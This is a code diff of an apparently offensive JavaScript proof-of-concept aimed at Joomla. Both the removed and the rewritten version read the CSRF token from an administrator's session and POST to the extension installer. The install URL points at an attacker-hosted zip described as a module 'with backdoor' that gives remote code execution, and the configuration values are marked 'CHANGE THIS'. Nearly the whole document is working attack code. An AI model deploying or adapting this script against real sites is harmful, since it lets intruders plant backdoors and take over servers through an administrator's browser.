@@ -1,17 +1,70 @@
-const exploitURL = 'http://192.168.5.5/mod_RCE_PoC.zip';  // !!! CHANGE THIS !!!
-const joomlaRoot = '';                                    // !!! CHANGE THIS !!!
-const installModuleURL = joomlaRoot + '/administrator/index.php?option=com_installer&view=install';
-const joomlaDashboardURL = joomlaRoot + '/administrator/index.php';
-const req = new XMLHttpRequest();
-req.open('GET', joomlaDashboardURL, false);
-req.send(null);
-const csrfToken = req.responseText.match(/"csrf.token":"([^"]*?)"/)[1];
-const bodyData = 'install_directory=/var/www/html/joomla/tmp&install_url=' + exploitURL + '&installtype=url&task=install.install&' + csrfToken + '=1';
-req.open('POST', installModuleURL, true);
-req.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
-req.send(bodyData);
-req.onreadystatechange = function() {
-  if (req.readyState == XMLHttpRequest.DONE) {
-    window.location.replace(joomlaDashboardURL);
+function displayLogMsg(inputLogMsg) {
+  function formatTime(inputTimeDigit, inputTotalDigits) {
+    return String(inputTimeDigit).padStart(inputTotalDigits, 0);
   }
+  let currentTime = new Date();
+  let currentTimeHr = formatTime(currentTime.getHours(), 2);
+  let currentTimeMin = formatTime(currentTime.getMinutes(), 2);
+  let currentTimeSec = formatTime(currentTime.getSeconds(), 2);
+  let currentTimeMsec = formatTime(currentTime.getMilliseconds(), 3);
+  console.log('[' + `${currentTimeHr}:${currentTimeMin}:${currentTimeSec}.${currentTimeMsec}` + '] ' + inputLogMsg);
 }
+// STEP 1 - REMOVE UNREQUIRED HTML ELEMENTS FROM DOM (E.G. COOKIE CONSENT POPUP)
+async function checkDom() {
+  displayLogMsg('DOM ELEMENTS DELETED');
+  return;
+}
+// STEP 2 - PREPARE EXPLOITATION CONTEXT (E.G. (RE)CONFIGURE COOKIES)
+async function startPoc() {
+  displayLogMsg('STARTING POC');
+  return;
+}
+// STEP 3 - EXECUTE PAYLOAD (HIGH-LEVEL OVERVIEW)
+async function executePayload() {
+  // GET TOKENS (CSRF)
+  return await getTokens(joomlaUriPathDashboard)
+    .then(result => {
+      displayLogMsg('CSRF token: ' + csrfToken);
+      // INSTALL MODULE WITH BACKDOOR CODE
+      installJoomlaModule(moduleUri, csrfToken);
+    });
+}
+async function getTokens(inputUri) {
+  return await getReponseBody(inputUri)
+    .then(responseBody => {
+      csrfToken = responseBody.match(/"csrf.token":"([^"]*?)"/)[1];
+    });
+}
+async function getReponseBody(inputUri) {
+  return await fetch(inputUri)
+    .then(response => response.text());
+}
+async function installJoomlaModule(inputModuleUri, inputCsrfToken) {
+  const requestBodyData = new URLSearchParams({
+    'install_directory': joomlaDirectoryPathTemp,
+    'install_url': inputModuleUri,
+    'installtype': 'url',
+    'task': 'install.install',
+    [inputCsrfToken]: '1'
+  });
+  displayLogMsg('SENDING REQUEST (INSTALL MODULE WITH BACKDOOR)');
+  fetch(joomlaUriPathInstallModule, {
+    method: 'POST',
+    body: requestBodyData
+  })
+    .then(response => response.text().then(data => {
+      displayLogMsg('   RESPONSE: ' + response.status);
+      window.location.replace(joomlaUriPathDashboard);
+    }));
+}
+// HARDCODED VALUES
+const moduleUri = 'http://192.168.8.24/mod_RCE_PoC.zip';      // !!! CHANGE THIS !!!
+const joomlaDirectoryPathTemp = '/var/www/html/joomla/tmp';   // !!! CHANGE THIS !!!
+const joomlaUriPathWebRoot = '/';                             // !!! CHANGE THIS !!!
+const joomlaUriPathInstallModule = joomlaUriPathWebRoot + 'administrator/index.php?option=com_installer&view=install';
+const joomlaUriPathDashboard = joomlaUriPathWebRoot + 'administrator/index.php';
+// START
+checkDom()
+  .then(result => startPoc())
+  .then(result => executePayload());
+// EoF
